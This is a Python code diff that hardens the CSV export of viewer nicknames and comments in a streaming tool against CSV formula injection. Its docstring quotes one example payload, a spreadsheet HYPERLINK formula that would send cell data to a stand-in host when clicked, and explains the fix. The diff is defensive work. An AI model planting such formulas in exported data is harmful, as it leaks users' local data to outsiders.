@@ -5862,6 +5862,23 @@ def _danmaku_dates_blocking(db_path: Path) -> list[str]:
             pass
 
 
+def _csv_cell(value: Any) -> Any:
+    """防 CSV 公式注入：以 `= + - @` 或制表/回车开头的单元格，Excel 会当公式执行。
+
+    昵称和弹幕内容是**观众可控**的。有人把昵称改成
+    `=HYPERLINK("http://x/?d="&A1,"点我")`，主播导出 CSV 用 Excel 打开时
+    就会被当成公式（点一下就把本机数据带出去）。这类攻击叫 CSV injection，
+    修法就是给这类单元格加一个前导单引号 —— Excel 会当成纯文本，肉眼几乎看不出。
+    数字（int/float）原样放行，避免把负数的 `-` 也当成注入。
+    """
+    if isinstance(value, (int, float)) and not isinstance(value, bool):
+        return value
+    text = "" if value is None else str(value)
+    if text and text[0] in ("=", "+", "-", "@", "\t", "\r"):
+        return "'" + text
+    return text
+
+
 def _danmaku_export_blocking(db_path: Path, date_from: str, date_to: str,
                              asc: bool,
                              ranges: list[tuple[int, int]] | None = None) -> str:
@@ -5892,7 +5909,8 @@ def _danmaku_export_blocking(db_path: Path, date_from: str, date_to: str,
         # 导出时间按配置时区呈现，和界面上看到的日期一致
         ts = (datetime.datetime.fromtimestamp(r["ts"], tzutil.get_tz())
               .strftime("%Y-%m-%d %H:%M:%S")) if r.get("ts") else ""
-        w.writerow([ts, r.get("uname", ""), r.get("uid", ""), r.get("content", "")])
+        w.writerow([ts, _csv_cell(r.get("uname", "")), _csv_cell(r.get("uid", "")),
+                    _csv_cell(r.get("content", ""))])
     return buf.getvalue()
 
 
